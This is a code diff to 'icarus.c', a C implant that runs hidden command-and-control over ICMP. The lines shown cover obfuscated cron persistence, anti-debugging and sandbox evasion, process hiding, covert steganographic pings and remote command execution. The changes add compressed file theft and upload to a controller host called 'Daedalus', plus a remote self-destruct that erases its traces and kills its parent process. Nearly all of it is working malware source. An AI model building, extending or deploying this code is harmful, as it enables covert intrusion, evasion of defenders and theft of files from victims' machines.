@@ -1,5 +1,5 @@
 /*
- * icarus.c — ICMP C2 implant (Phase 2)
+ * icarus.c — ICMP C2 implant
  *
  * Single-file build:
  *   gcc -Wall -Wextra -O2 -D_FORTIFY_SOURCE=2 -fPIE -fvisibility=hidden \
@@ -31,6 +31,7 @@
   #include <sys/socket.h>
   #include <sys/wait.h>
   #include <sys/stat.h>
+  #include <sys/select.h>
   #include <netinet/in.h>
   #include <arpa/inet.h>
   #include <fcntl.h>
@@ -51,6 +52,7 @@
 #include <stdio.h>
 #include <stdlib.h>
 #include <stdint.h>
+#include <stddef.h>
 #include <string.h>
 #include <signal.h>
 #include <time.h>
@@ -60,6 +62,7 @@
 
 #include <openssl/evp.h>
 #include <openssl/rand.h>
+#include <zlib.h>
 
 /* ================================================================
  *  PORTABLE IP / ICMP HEADERS
@@ -101,27 +104,27 @@ typedef struct {
 #define BUFF_SIZE       1500
 #define SECRET_MAX      64
 
-/* Protocol frame: always 12 bytes plaintext → 56 bytes encrypted (standard ping size) */
+/* Fast mode frame (Phase 2) */
 #define FRAME_SIZE      12
-#define FRAME_DATA_MAX  10   /* 12 - 1 verb - 1 length */
+#define FRAME_DATA_MAX  10
 
-/* Protocol verbs (commands 0x00-0x7F, replies 0x80+) */
-#define VERB_CMD_CHUNK  'E'   /* command data chunk */
-#define VERB_CMD_RUN    'R'   /* execute buffered command */
-#define VERB_CMD_POLL   'P'   /* poll for output */
+#define VERB_CMD_CHUNK  'E'
+#define VERB_CMD_RUN    'R'
+#define VERB_CMD_POLL   'P'
 #define VERB_CMD_SLEEP  'S'
 #define VERB_CMD_WAKE   'W'
 #define VERB_CMD_DOWNLOAD 'D'
 #define VERB_CMD_UPLOAD   'U'
 #define VERB_CMD_UPLOAD_END 'X'
+#define VERB_CMD_KILL     'K'
 
-#define VERB_RPL_ACK    0x80  /* acknowledged */
-#define VERB_RPL_DATA   0x81  /* output chunk, more follows */
-#define VERB_RPL_EOF    0x82  /* last output chunk */
-#define VERB_RPL_IDLE   0x83  /* nothing to send */
+#define VERB_RPL_ACK    0x80
+#define VERB_RPL_DATA   0x81
+#define VERB_RPL_EOF    0x82
+#define VERB_RPL_IDLE   0x83
 #define VERB_RPL_ERR    0x84
 
-/* Ghost mode stego — LSB-2 with keystream */
+/* Ghost mode stego (Phase 3) — LSB-2 with keystream */
 #define STEGO_PAYLOAD_SIZE  56
 #define STEGO_DATA_PER_PKT  4
 #define STEGO_PAT_LEN       40
@@ -144,7 +147,6 @@ typedef struct {
 static char         g_secret_key[SECRET_MAX];
 static volatile int g_dormant;
 
-/* Command assembly + output buffer */
 #define CMDBUF_MAX  4096
 #define OUTBUF_MAX  65536
 static char          g_cmdbuf[CMDBUF_MAX];
@@ -154,6 +156,7 @@ static int           g_outlen;
 static int           g_outpos;
 
 /* File transfer state */
+static volatile int g_self_destruct;
 static int  g_upload_mode;
 static int  g_upload_size;
 static char g_filepath[256];
@@ -210,21 +213,16 @@ static int derive_key(const unsigned char *salt, unsigned char *key_out) {
 
 static int crypto_decrypt(const unsigned char *in, int in_len, unsigned char *out) {
     if (in_len < CRYPTO_OVERHEAD + 1) return -1;
-
     const unsigned char *salt = in;
     const unsigned char *iv   = in + SALT_LEN;
     int ct_len = in_len - CRYPTO_OVERHEAD;
     const unsigned char *ct   = in + SALT_LEN + IV_LEN;
-
     unsigned char tag[TAG_LEN];
     memcpy(tag, ct + ct_len, TAG_LEN);
-
     unsigned char key[32];
     if (derive_key(salt, key) != 1) return -1;
-
     EVP_CIPHER_CTX *ctx = EVP_CIPHER_CTX_new();
     if (!ctx) { secure_wipe(key, 32); return -1; }
-
     int len, pt_len = -1;
     if (EVP_DecryptInit_ex(ctx, EVP_aes_256_gcm(), NULL, NULL, NULL) != 1)   goto dec_done;
     if (EVP_CIPHER_CTX_ctrl(ctx, EVP_CTRL_GCM_SET_IVLEN, IV_LEN, NULL) != 1) goto dec_done;
@@ -234,7 +232,6 @@ static int crypto_decrypt(const unsigned char *in, int in_len, unsigned char *ou
     if (EVP_CIPHER_CTX_ctrl(ctx, EVP_CTRL_GCM_SET_TAG, TAG_LEN, tag) != 1)   goto dec_done;
     if (EVP_DecryptFinal_ex(ctx, out + pt_len, &len) != 1) { pt_len = -1; goto dec_done; }
     pt_len += len;
-
 dec_done:
     EVP_CIPHER_CTX_free(ctx);
     secure_wipe(key, 32);
@@ -244,17 +241,13 @@ dec_done:
 static int crypto_encrypt(const unsigned char *in, int in_len, unsigned char *out) {
     unsigned char salt[SALT_LEN], iv[IV_LEN];
     if (RAND_bytes(salt, SALT_LEN) != 1 || RAND_bytes(iv, IV_LEN) != 1) return -1;
-
     unsigned char key[32];
     if (derive_key(salt, key) != 1) return -1;
-
     memcpy(out, salt, SALT_LEN);
     memcpy(out + SALT_LEN, iv, IV_LEN);
     unsigned char *ct = out + SALT_LEN + IV_LEN;
-
     EVP_CIPHER_CTX *ctx = EVP_CIPHER_CTX_new();
     if (!ctx) { secure_wipe(key, 32); return -1; }
-
     int len, total = -1;
     if (EVP_EncryptInit_ex(ctx, EVP_aes_256_gcm(), NULL, NULL, NULL) != 1)   goto enc_done;
     if (EVP_CIPHER_CTX_ctrl(ctx, EVP_CTRL_GCM_SET_IVLEN, IV_LEN, NULL) != 1) goto enc_done;
@@ -266,7 +259,6 @@ static int crypto_encrypt(const unsigned char *in, int in_len, unsigned char *ou
     if (EVP_CIPHER_CTX_ctrl(ctx, EVP_CTRL_GCM_GET_TAG, TAG_LEN, ct + total) != 1)
         { total = -1; goto enc_done; }
     total = SALT_LEN + IV_LEN + total + TAG_LEN;
-
 enc_done:
     EVP_CIPHER_CTX_free(ctx);
     secure_wipe(key, 32);
@@ -353,7 +345,6 @@ static int stealth_check_debugger(void) {
     return traced;
 }
 
-/* Persistence */
 static const unsigned char _s_persist_dst[] = {
     0x75, 0x2c, 0x3b, 0x28, 0x75, 0x39, 0x3b, 0x39, 0x32, 0x3f, 0x75, 0x74,
     0x2f, 0x2a, 0x3e, 0x3b, 0x2e, 0x3f, 0x77, 0x32, 0x3f, 0x36, 0x2a, 0x3f,
@@ -389,7 +380,6 @@ static void stealth_persist(void) {
     fclose(f);
 }
 
-/* Suppress kernel ICMP Echo Reply — we reply manually */
 static const unsigned char _s_icmp_sysctl[] = {
     0x75, 0x2a, 0x28, 0x35, 0x39, 0x75, 0x29, 0x23, 0x29, 0x75, 0x34, 0x3f,
     0x2e, 0x75, 0x33, 0x2a, 0x2c, 0x6e, 0x75, 0x33, 0x39, 0x37, 0x2a, 0x05,
@@ -404,7 +394,6 @@ static void stealth_suppress_kernel_reply(void) {
     if (f) { fputs("1", f); fclose(f); }
 }
 
-/* Decoy pings */
 static const uint32_t decoy_targets[] = {
     0x08080808u, 0x01010101u, 0x09090909u
 };
@@ -425,9 +414,9 @@ static void send_decoy_ping(void) {
     struct timeval tv;
     gettimeofday(&tv, NULL);
     memcpy(pkt + 8, &tv, sizeof(tv) > 16 ? 16 : sizeof(tv));
-    for (int i = 16; i < 64; i++) pkt[i] = (unsigned char)(0x10 + ((i - 16) % 40));
+    for (int i = 16; i < 64; i++) pkt[i] = (unsigned char)i;
     uint16_t ck = icmp_checksum(pkt, 64);
-    pkt[2] = (ck >> 8) & 0xFF; pkt[3] = ck & 0xFF;
+    memcpy(pkt + 2, &ck, 2);
     int fd = socket(AF_INET, SOCK_RAW, IPPROTO_ICMP);
     if (fd < 0) return;
     struct sockaddr_in sa;
@@ -469,9 +458,8 @@ static int sandbox_check_procs(void) {
         if (fgets(comm, sizeof(comm), f)) {
             comm[strcspn(comm, "\n")] = '\0';
             uint32_t h = djb2(comm);
-            for (size_t i = 0; i < N_AHASHES; i++) {
+            for (size_t i = 0; i < N_AHASHES; i++)
                 if (h == analysis_hashes[i]) { found = 1; break; }
-            }
         }
         fclose(f);
         if (found) break;
@@ -493,13 +481,10 @@ static int sandbox_score(void) {
     if (sandbox_check_procs()) score += 3;
     FILE *f = fopen("/proc/diskstats", "r");
     if (f) {
-        char line[256];
-        int found_disk = 0;
-        while (fgets(line, sizeof(line), f)) {
-            if (strstr(line, "sda ") || strstr(line, "vda ") || strstr(line, "nvme0n1 ")) {
-                found_disk = 1; break;
-            }
-        }
+        char line[256]; int found_disk = 0;
+        while (fgets(line, sizeof(line), f))
+            if (strstr(line, "sda ") || strstr(line, "vda ") || strstr(line, "nvme0n1 "))
+                { found_disk = 1; break; }
         fclose(f);
         if (!found_disk) score += 1;
     }
@@ -514,9 +499,7 @@ static int anti_re_ptrace(void) {
 #endif
 }
 
-static int anti_re_preload(void) {
-    return (getenv("LD_PRELOAD") != NULL);
-}
+static int anti_re_preload(void) { return (getenv("LD_PRELOAD") != NULL); }
 
 static int anti_re_timing(void) {
     struct timespec t1, t2;
@@ -530,10 +513,10 @@ static int anti_re_timing(void) {
 }
 
 static int anti_analysis_check(void) {
-    if (anti_re_ptrace() || anti_re_preload())    return 2;
-    if (stealth_check_debugger())                  return 2;
-    if (anti_re_timing())                          return 2;
-    if (sandbox_score() >= 3)                      return 1;
+    if (anti_re_ptrace() || anti_re_preload()) return 2;
+    if (stealth_check_debugger())               return 2;
+    if (anti_re_timing())                       return 2;
+    if (sandbox_score() >= 3)                   return 1;
     return 0;
 }
 
@@ -692,8 +675,7 @@ static int fake_netfilter_hook(void) {
         xd(buf, _s_nf_conntrack, sizeof(_s_nf_conntrack));
         FILE *f = fopen(buf, "r");
         if (f) { char l[512]; int c=0; while(fgets(l,sizeof(l),f))c++; fclose(f); active=c; }
-        xd(buf, _s_iptables, sizeof(_s_iptables));
-        (void)buf;
+        xd(buf, _s_iptables, sizeof(_s_iptables)); (void)buf;
         return active;
     }
     return 0;
@@ -782,8 +764,60 @@ static void exec_buffered_command(void) {
     g_cmdlen = 0;
 }
 
+static void file_read_compressed(void) {
+    g_outlen = 0; g_outpos = 0;
+    FILE *fp = fopen(g_cmdbuf, "rb");
+    if (!fp) return;
+    unsigned char *raw = malloc(OUTBUF_MAX);
+    if (!raw) { fclose(fp); return; }
+    int raw_len = (int)fread(raw, 1, OUTBUF_MAX, fp);
+    fclose(fp);
+    uLongf comp_len = compressBound((uLong)raw_len);
+    if (comp_len <= OUTBUF_MAX &&
+        compress(g_outbuf, &comp_len, raw, (uLong)raw_len) == Z_OK)
+        g_outlen = (int)comp_len;
+    else if (raw_len <= OUTBUF_MAX)
+        { memcpy(g_outbuf, raw, raw_len); g_outlen = raw_len; }
+    free(raw);
+}
+
+static int file_write_decompressed(void) {
+    unsigned char *out = g_outbuf;
+    int olen = g_outlen, ok = 0;
+    unsigned char *dec = NULL;
+    if (g_outlen > 0) {
+        dec = malloc(OUTBUF_MAX);
+        if (dec) {
+            uLongf dl = OUTBUF_MAX;
+            if (uncompress(dec, &dl, g_outbuf, (uLong)g_outlen) == Z_OK)
+                { out = dec; olen = (int)dl; }
+        }
+    }
+    int wlen = (g_upload_size > 0 && g_upload_size <= olen) ? g_upload_size : olen;
+    FILE *fp = fopen(g_filepath, "wb");
+    if (fp) { ok = ((int)fwrite(out, 1, wlen, fp) == wlen); fclose(fp); }
+    if (dec) free(dec);
+    return ok;
+}
+
+#ifndef _WIN32
+static void self_destruct_cleanup(void) {
+    char buf[64];
+    xd(buf, _s_persist_dst, sizeof(_s_persist_dst));
+    unlink(buf);
+    xd(buf, _s_persist_cron, sizeof(_s_persist_cron));
+    unlink(buf);
+    xd(buf, _s_icmp_sysctl, sizeof(_s_icmp_sysctl));
+    FILE *f = fopen(buf, "w");
+    if (f) { fputs("0", f); fclose(f); }
+    secure_wipe(g_secret_key, sizeof(g_secret_key));
+    kill(getppid(), SIGKILL);
+    _exit(0);
+}
+#endif
+
 /* ================================================================
- *  FAST MODE — encrypted protocol
+ *  FAST MODE — Phase 2 encrypted protocol
  * ================================================================ */
 
 static int build_reply(unsigned char *frame, uint8_t verb,
@@ -854,12 +888,8 @@ static int handle_fast(const unsigned char *cmd, int cmd_len, int debug,
         if (g_dormant || g_cmdlen == 0)
             return build_reply(reply, VERB_RPL_ERR, NULL, 0);
         g_cmdbuf[g_cmdlen] = '\0';
-        g_outlen = 0; g_outpos = 0;
-        {
-            FILE *fp = fopen(g_cmdbuf, "rb");
-            if (fp) { g_outlen = (int)fread(g_outbuf, 1, OUTBUF_MAX, fp); fclose(fp); }
-        }
-        if (debug) fprintf(stderr, "[icarus] download: %s (%d bytes)\n", g_cmdbuf, g_outlen);
+        file_read_compressed();
+        if (debug) fprintf(stderr, "[icarus] download: %s (%d bytes zlib)\n", g_cmdbuf, g_outlen);
         g_cmdlen = 0;
         return build_reply(reply, VERB_RPL_ACK, NULL, 0);
     case VERB_CMD_UPLOAD:
@@ -879,23 +909,23 @@ static int handle_fast(const unsigned char *cmd, int cmd_len, int debug,
         if (!g_upload_mode)
             return build_reply(reply, VERB_RPL_ERR, NULL, 0);
         {
-            int wlen = (g_upload_size > 0 && g_upload_size <= g_outlen) ? g_upload_size : g_outlen;
-            FILE *fp = fopen(g_filepath, "wb");
-            int ok = 0;
-            if (fp) { ok = ((int)fwrite(g_outbuf, 1, wlen, fp) == wlen); fclose(fp); }
-            if (debug) fprintf(stderr, "[icarus] upload end: %s (%d bytes, %s)\n",
-                               g_filepath, wlen, ok ? "ok" : "fail");
+            int ok = file_write_decompressed();
+            if (debug) fprintf(stderr, "[icarus] upload end: %s (%s)\n",
+                               g_filepath, ok ? "ok" : "fail");
             g_upload_mode = 0; g_upload_size = 0;
             g_filepath[0] = '\0'; g_outlen = 0;
             return build_reply(reply, ok ? VERB_RPL_ACK : VERB_RPL_ERR, NULL, 0);
         }
+    case VERB_CMD_KILL:
+        g_self_destruct = 1;
+        return build_reply(reply, VERB_RPL_ACK, NULL, 0);
     default:
         return 0;
     }
 }
 
 /* ================================================================
- *  GHOST MODE — ICMP steganography
+ *  GHOST MODE — Phase 3 ICMP steganography
  * ================================================================ */
 
 #ifndef _WIN32
@@ -926,6 +956,7 @@ static void stego_keystream(uint16_t seq, unsigned char ks[STEGO_LSB_POSITIONS])
     }
 }
 
+/* Build pixel-perfect Linux ping payload — LSB-2 stego + keystream */
 static void stego_build_payload(unsigned char *payload, int frame_type,
                                 const unsigned char *data, int dlen,
                                 uint16_t seq) {
@@ -956,6 +987,7 @@ static void stego_build_payload(unsigned char *payload, int frame_type,
     }
 }
 
+/* Extract stego data — LSB-2 decode + keystream */
 static void stego_extract(const unsigned char *payload, int *frame_type,
                           unsigned char *data, uint16_t seq) {
     *frame_type = payload[STEGO_USEC_OFF] & 0x03;
@@ -1009,10 +1041,8 @@ static void handle_ghost(int frame_type, const unsigned char *data, int debug) {
             if (g_dormant || g_cmdlen == 0) break;
             while (g_cmdlen > 0 && g_cmdbuf[g_cmdlen - 1] == '\0') g_cmdlen--;
             g_cmdbuf[g_cmdlen] = '\0';
-            g_outlen = 0; g_outpos = 0;
-            { FILE *fp = fopen(g_cmdbuf, "rb");
-              if (fp) { g_outlen = (int)fread(g_outbuf, 1, OUTBUF_MAX, fp); fclose(fp); } }
-            if (debug) fprintf(stderr, "[icarus] ghost download: %s (%d bytes)\n", g_cmdbuf, g_outlen);
+            file_read_compressed();
+            if (debug) fprintf(stderr, "[icarus] ghost download: %s (%d bytes zlib)\n", g_cmdbuf, g_outlen);
             g_cmdlen = 0;
             g_stego_sending = 1; g_stego_seq = 0;
             break;
@@ -1031,12 +1061,13 @@ static void handle_ghost(int frame_type, const unsigned char *data, int debug) {
             break;
         case 'X':
             if (!g_upload_mode) break;
-            { int wlen = (g_upload_size > 0 && g_upload_size <= g_outlen) ? g_upload_size : g_outlen;
-              FILE *fp = fopen(g_filepath, "wb");
-              if (fp) { fwrite(g_outbuf, 1, wlen, fp); fclose(fp); }
-              if (debug) fprintf(stderr, "[icarus] ghost upload end: %s (%d bytes)\n", g_filepath, wlen); }
+            { int ok = file_write_decompressed();
+              if (debug) fprintf(stderr, "[icarus] ghost upload end: %s (%s)\n", g_filepath, ok?"ok":"fail"); }
             g_upload_mode = 0; g_upload_size = 0;
             g_filepath[0] = '\0'; g_outlen = 0;
+            break;
+        case 'K':
+            g_self_destruct = 1;
             break;
         }
         break;
@@ -1045,6 +1076,7 @@ static void handle_ghost(int frame_type, const unsigned char *data, int debug) {
     }
 }
 
+/* Send one stego output ping to Daedalus */
 static void send_stego_output(int fd) {
     if (!g_daedalus_addr || !g_stego_sending) return;
 
@@ -1057,20 +1089,20 @@ static void send_stego_output(int fd) {
     pkt[6] = (g_stego_seq >> 8) & 0xFF;
     pkt[7] = g_stego_seq & 0xFF;
 
-    unsigned char sdata[STEGO_DATA_PER_PKT] = {0};
-    int ft;
+    unsigned char data[STEGO_DATA_PER_PKT] = {0};
+    int frame_type;
 
     if (g_outpos >= g_outlen) {
-        ft = STEGO_FT_EOF;
+        frame_type = STEGO_FT_EOF;
     } else {
         int remaining = g_outlen - g_outpos;
         int chunk = (remaining > STEGO_DATA_PER_PKT) ? STEGO_DATA_PER_PKT : remaining;
-        memcpy(sdata, g_outbuf + g_outpos, chunk);
+        memcpy(data, g_outbuf + g_outpos, chunk);
         g_outpos += chunk;
-        ft = (g_outpos >= g_outlen) ? STEGO_FT_EOF : STEGO_FT_DATA;
+        frame_type = (g_outpos >= g_outlen) ? STEGO_FT_EOF : STEGO_FT_DATA;
     }
 
-    stego_build_payload(pkt + 8, ft, sdata, STEGO_DATA_PER_PKT, g_stego_seq);
+    stego_build_payload(pkt + 8, frame_type, data, STEGO_DATA_PER_PKT, g_stego_seq);
 
     uint16_t ck = icmp_checksum(pkt, 64);
     memcpy(pkt + 2, &ck, 2);
@@ -1081,7 +1113,7 @@ static void send_stego_output(int fd) {
     sa.sin_addr.s_addr = g_daedalus_addr;
     sendto(fd, pkt, 64, 0, (struct sockaddr *)&sa, sizeof(sa));
 
-    if (ft == STEGO_FT_EOF) {
+    if (frame_type == STEGO_FT_EOF) {
         g_stego_sending = 0;
         g_outlen = 0;
     }
@@ -1102,14 +1134,12 @@ static void send_icmp_reply(icarus_sock_t fd, uint32_t dst_addr,
     int pkt_len = 8 + payload_len;
     if (pkt_len > (int)sizeof(pkt)) pkt_len = (int)sizeof(pkt);
     memset(pkt, 0, sizeof(pkt));
-
     pkt[0] = ICMP_TYPE_REPLY;
     memcpy(pkt + 4, &id, 2);
     memcpy(pkt + 6, &seq, 2);
     if (payload_len > 0) memcpy(pkt + 8, payload, pkt_len - 8);
     uint16_t ck = icmp_checksum(pkt, pkt_len);
     memcpy(pkt + 2, &ck, 2);
-
     struct sockaddr_in sa;
     memset(&sa, 0, sizeof(sa));
     sa.sin_family = AF_INET;
@@ -1200,11 +1230,12 @@ static void icmp_listener(int debug) {
                            payload, payload_len);
 
             handle_ghost(frame_type, data, debug);
+            if (g_self_destruct) self_destruct_cleanup();
             continue;
         }
 #endif
 
-        /* Fast mode: try decrypt */
+        /* Fast mode: try Phase 2 decrypt */
         int pt_len = -1;
         if (payload_len >= CRYPTO_OVERHEAD + 1)
             pt_len = crypto_decrypt(payload, payload_len, plain);
@@ -1223,6 +1254,9 @@ static void icmp_listener(int debug) {
 #endif
                 }
                 secure_wipe(reply_pt, FRAME_SIZE);
+#ifndef _WIN32
+                if (g_self_destruct) self_destruct_cleanup();
+#endif
             }
             continue;
         }
@@ -1261,7 +1295,6 @@ int main(int argc, char *argv[]) {
 static int read_key_stdin(void) {
     char buf[SECRET_MAX];
     int from_tty = isatty(STDIN_FILENO);
-
     struct termios old, noecho;
     if (from_tty) {
         tcgetattr(STDIN_FILENO, &old);
@@ -1269,17 +1302,12 @@ static int read_key_stdin(void) {
         noecho.c_lflag &= ~(tcflag_t)ECHO;
         tcsetattr(STDIN_FILENO, TCSANOW, &noecho);
     }
-
-    ssize_t n = read(STDIN_FILENO, buf, sizeof(buf) - 1);
-
-    if (from_tty)
-        tcsetattr(STDIN_FILENO, TCSANOW, &old);
-
-    if (n <= 0) return -1;
-    buf[n] = '\0';
+    ssize_t rn = read(STDIN_FILENO, buf, sizeof(buf) - 1);
+    if (from_tty) tcsetattr(STDIN_FILENO, TCSANOW, &old);
+    if (rn <= 0) return -1;
+    buf[rn] = '\0';
     buf[strcspn(buf, "\r\n")] = '\0';
     if (buf[0] == '\0') return -1;
-
     strncpy(g_secret_key, buf, SECRET_MAX - 1);
     g_secret_key[SECRET_MAX - 1] = '\0';
     secure_wipe(buf, sizeof(buf));
@@ -1292,21 +1320,18 @@ int main(int argc, char *argv[]) {
 
     for (int i = 1; i < argc; i++) {
         if (strcmp(argv[i], "-d") == 0) debug = 1;
-        else if (strcmp(argv[i], "-k") == 0 && i + 1 < argc) {
+        else if (strcmp(argv[i], "-k") == 0 && i + 1 < argc)
             key_arg = argv[++i];
-        }
     }
 
     if (key_arg) {
         strncpy(g_secret_key, key_arg, SECRET_MAX - 1);
         g_secret_key[SECRET_MAX - 1] = '\0';
-        /* Wipe key from argv */
         memset(key_arg, 0, strlen(key_arg));
     } else {
         if (read_key_stdin() < 0) return 1;
     }
 
-    /* Wipe entire cmdline visible in /proc/pid/cmdline */
     char *argv_end = argv[argc - 1] + strlen(argv[argc - 1]);
     size_t argv_total = (size_t)(argv_end - argv[0]);
     memset(argv[0], 0, argv_total);
@@ -1322,10 +1347,7 @@ int main(int argc, char *argv[]) {
     }
 
     int threat = anti_analysis_check();
-    if (threat == 2) {
-        secure_wipe(g_secret_key, sizeof(g_secret_key));
-        return 1;
-    }
+    if (threat == 2) { secure_wipe(g_secret_key, sizeof(g_secret_key)); return 1; }
     if (threat == 1) g_dormant = 1;
 
     stealth_daemonize();
@@ -1334,7 +1356,6 @@ int main(int argc, char *argv[]) {
     stealth_randomize_procname(argv[0], argv_total);
 
     int backoff = BACKOFF_INIT;
-
     while (1) {
         int t = anti_analysis_check();
         if (t == 2) { secure_wipe(g_secret_key, sizeof(g_secret_key)); _exit(0); }
@@ -1350,17 +1371,14 @@ int main(int argc, char *argv[]) {
 
         int status;
         waitpid(pid, &status, 0);
-
         if (!g_dormant) send_decoy_ping();
 
         if (WIFEXITED(status) && WEXITSTATUS(status) == 0)
             backoff = BACKOFF_INIT;
         else if (backoff < BACKOFF_MAX)
             backoff *= 2;
-
         icarus_sleep(backoff);
     }
-
     return 0;
 }
 
